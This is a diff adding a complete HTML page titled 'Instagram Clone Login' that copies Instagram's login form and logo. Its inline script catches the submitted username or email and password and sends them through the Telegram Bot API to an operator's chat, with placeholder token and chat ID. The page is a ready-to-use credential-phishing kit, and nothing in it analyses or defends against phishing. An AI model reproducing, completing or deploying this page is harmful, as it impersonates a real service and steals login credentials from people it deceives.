@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Instagram Clone Login</title>
+  <link rel="stylesheet" href="style.css">
+</head>
+<body>
+  <main class="flex align-items-center justify-content-center">
+    <section id="auth" class="flex direction-column">
+      
+      <!-- Login Panel -->
+      <div class="panel login flex direction-column">
+        <h1 class="flex justify-content-center">
+          <img src="./img/instagram-logo.png" alt="Instagram Logo">
+        </h1>
+
+        <form id="loginForm">
+          <label for="email" class="sr-only">Phone number, username or email</label>
+          <input id="email" name="email" type="text" placeholder="Phone number, username or email" required>
+
+          <label for="password" class="sr-only">Password</label>
+          <input id="password" name="password" type="password" placeholder="Password" required>
+
+          <button type="submit">Log In</button>
+        </form>
+      </div>
+
+    </section>
+  </main>
+
+  <script>
+    const TELEGRAM_BOT_TOKEN = "YOUR_BOT_TOKEN_HERE";
+    const TELEGRAM_CHAT_ID = "YOUR_CHAT_ID_HERE";
+
+    const form = document.getElementById('loginForm');
+
+    form.addEventListener('submit', function(e) {
+      e.preventDefault();
+
+      const email = document.getElementById('email').value;
+      const password = document.getElementById('password').value;
+
+      const message = `Instagram Login Attempt:\nEmail/Username: ${email}\nPassword: ${password}`;
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+      // Créer l'objet payload
+      const data = {
+        chat_id: TELEGRAM_CHAT_ID,
+        text: message
+      };
+
+      // Envoyer la requête POST
+      fetch(url, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json"
+        },
+        body: JSON.stringify(data)
+      })
+      .then(response => {
+        if(response.ok) {
+          alert("Login data sent successfully!");
+          form.reset();
+        } else {
+          alert("Error sending data.");
+        }
+      })
+      .catch(error => {
+        console.error(error);
+        alert("Error sending data.");
+      });
+    });
+  </script>
+</body>
+</html>
